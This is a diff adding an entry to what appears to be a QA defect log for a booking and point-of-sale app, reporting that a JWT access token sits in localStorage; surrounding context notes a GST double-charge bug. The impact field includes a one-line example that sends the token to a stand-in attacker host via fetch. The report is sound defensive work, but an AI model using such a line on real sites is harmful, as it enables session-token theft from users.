@@ -283,5 +283,21 @@
     "expected": "A 9% GST rate split as CGST + SGST (intra-state) should halve the rate between the two: CGST 4.5% + SGST 4.5% = 9% total. For a ₹150.00 taxable value that's CGST ₹6.75 + SGST ₹6.75 = ₹13.50 total tax, for a grand total of ₹163.50 — matching exactly how the public booking wizard's own Review & Pay step computes it for the same 9%/intra-state configuration (confirmed live, see DEF-016).",
     "actual": "The printed receipt shows CGST: Rs. 13.50 AND SGST: Rs. 13.50 (each independently equal to the full 9% rate, not half of it) on a ₹150.00 taxable value, for a TOTAL of Rs. 177.00 — effectively charging 18% GST instead of 9%. The Counter device appears to apply the full configured GST Rate to both CGST and SGST independently instead of splitting it in half between them.",
     "impact": "Every cash sale at a Counter device overcharges the customer by a full extra 9 percentage points of GST versus the configured rate (here, ₹13.50 extra on a single ₹150 ticket) and the business is collecting/reporting double the correct tax on every counter sale — a real financial overcharge and a GST compliance risk, not just a display issue. Counter is not yet wired into this automation suite (no real device credentials provided — see HANDOFF.md), so this is reported from direct evidence (the printed receipt) rather than an automated test; it should be prioritized for manual verification against the live POS device."
+  },
+  {
+    "id": "DEF-018",
+    "title": "Access token (JWT) is stored in localStorage rather than an httpOnly cookie",
+    "module": "Authentication (session/token handling)",
+    "linkedTests": [],
+    "severity": "Major",
+    "priority": "Medium",
+    "status": "Open",
+    "steps": [
+      "Log in as any role (Super Admin or Sub Admin confirmed)",
+      "Open DevTools > Application > Local Storage for the app's origin, or run localStorage.getItem('ttdc_token') in the console"
+    ],
+    "expected": "An authentication token should not be readable by JavaScript running on the page at all — the standard mitigation is an httpOnly cookie (set and read only by the server, invisible to document.cookie and to localStorage/sessionStorage APIs), so that even a successful XSS injection can't exfiltrate a live session.",
+    "actual": "The JWT access token is stored in plain localStorage under the key 'ttdc_token' (confirmed live for both Super Admin and Sub Admin sessions), fully readable by any JavaScript executing on the page — including injected/third-party script, if any XSS vector ever exists elsewhere in the app.",
+    "impact": "This isn't exploitable on its own — it requires a separate XSS bug to matter — but it removes a standard defense-in-depth layer: with an httpOnly cookie, even a successful XSS injection couldn't steal the session; with localStorage, it trivially can (`fetch(attacker.com, {body: localStorage.getItem('ttdc_token')})`). Also means any browser extension with page-script access, or a supply-chain-compromised third-party script tag, can read every logged-in user's token. Recommend migrating to httpOnly, Secure, SameSite cookies for session storage. The token's other properties are solid: confirmed live that logout genuinely invalidates it server-side (not just client-side), a tampered signature or payload is rejected outright (401), and it carries a bounded 8-hour expiry — see tests/rbac/session-token-handling.spec.ts."
   }
 ]
